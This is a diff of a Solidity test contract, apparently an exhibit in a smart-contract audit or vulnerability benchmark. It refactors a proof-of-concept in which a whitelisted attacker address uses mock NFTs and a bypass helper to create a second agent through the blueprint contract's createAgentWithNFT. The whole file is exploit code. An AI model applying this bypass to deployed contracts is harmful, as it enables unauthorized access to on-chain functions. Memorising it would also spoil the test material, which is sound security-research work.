@@ -5,42 +5,55 @@ import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_96_L00_r1 is ExhibitHarness {
-    function exploit() internal override {
-        _impact("token_decimals", 18);
+    address private attacker;
+    MockERC721 private nft;
+    string private constant PROPOSAL = "proposal";
+    string private constant SERVER_URL = "app.crestal.network";
 
-        address attacker = address(0xBEEF);
-        MockERC721 nft = new MockERC721();
+    function _setup() private {
+        attacker = address(0xA11CE);
+        nft = new MockERC721();
 
         blueprint.setNFTContractAddress(address(nft));
-        nft.mint(attacker, 1);
-        nft.mint(attacker, 2);
         blueprint.addWhitelistAddress(attacker);
 
-        bytes32 p1 = bytes32(uint256(0x1001));
-        bytes32 p2 = bytes32(uint256(0x1002));
+        nft.mint(attacker, 1);
+        nft.mint(attacker, 2);
 
-        vm.startPrank(attacker);
+        _attacker(attacker);
+    }
 
-        bool ok = _bypass(
-            "whitelistedUserCreatesAgentViaNFT",
-            address(blueprint),
-            abi.encodeWithSignature(
-                "createAgentWithNFT(bytes32,string,address,string,uint256)",
-                p1,
-                "proposal",
-                address(0),
-                "url",
-                1
-            )
+    function _firstAgent() private returns (bytes32) {
+        vm.prank(attacker);
+        return blueprint.createAgentWithNFT(bytes32(uint256(1)), PROPOSAL, address(0), SERVER_URL, 1);
+    }
+
+    function _secondAgentViaBypass() private returns (bool) {
+        bytes memory data = abi.encodeWithSignature(
+            "createAgentWithNFT(bytes32,string,address,string,uint256)",
+            bytes32(uint256(2)),
+            PROPOSAL,
+            address(0),
+            SERVER_URL,
+            2
         );
+
+        vm.prank(attacker);
+        return _bypass("whitelistedUserCreatesSecondAgentViaNFT", address(blueprint), data);
+    }
+
+    function exploit() internal override {
+        _impact("token_decimals", 18);
+        _setup();
+
+        bytes32 req1 = _firstAgent();
+        assertTrue(req1 != bytes32(0), "first agent not created");
+
+        bool ok = _secondAgentViaBypass();
         assertTrue(ok, "bypass failed");
 
-        bytes32 req2 = blueprint.createAgentWithNFT(p2, "proposal", address(0), "url", 2);
-        vm.stopPrank();
-
-        assertTrue(req2 != bytes32(0), "second agent not created");
+        bytes32 req2 = blueprint.getLatestDeploymentRequestID(attacker);
+        assertTrue(req2 != bytes32(0) && req2 != req1, "second agent not created");
         assertEq(uint256(blueprint.whitelistUsers(attacker)), 1, "whitelist status changed");
-        assertEq(uint256(blueprint.nftTokenIdMap(1)), 2, "token 1 not used");
-        assertEq(uint256(blueprint.nftTokenIdMap(2)), 2, "token 2 not used");
     }
 }
